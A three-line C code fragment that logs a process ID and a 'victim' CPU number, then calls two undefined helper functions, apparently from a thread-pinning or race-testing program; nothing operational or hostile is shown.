     logf("[+] pid=%d cpu=%d (victim)\n", getpid(), g_cpus.victim);
     enable_events();
     kick_rss();
